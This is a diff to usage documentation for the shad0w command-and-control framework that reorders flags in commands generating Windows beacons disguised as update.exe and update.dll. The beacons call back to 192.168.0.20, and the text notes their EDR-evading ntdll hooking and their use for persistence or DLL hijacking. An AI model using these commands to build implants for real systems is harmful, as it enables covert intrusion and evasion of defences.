@@ -88,7 +88,7 @@ Use the -d flag to compile the beacon in debug mode.
 * Generate a 64-bit Windows secure staged beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure -f exe -H 192.168.0.20 -o update-staged.exe
+shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f exe -o update-staged.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -102,7 +102,7 @@ It may work on other systems as well.
 * Generate a 64-bit Windows secure static beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure/static -f exe -H 192.168.0.20 -o update.exe
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f exe -o update.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -121,7 +121,7 @@ Size: 753648 bytes
 This payload can be used for persistence or DLL hijacking.
 
 ```
-shad0w beacon -p x64/windows/secure/static -f dll -H 192.168.0.20 -o update.dll
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f dll -o update.dll
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
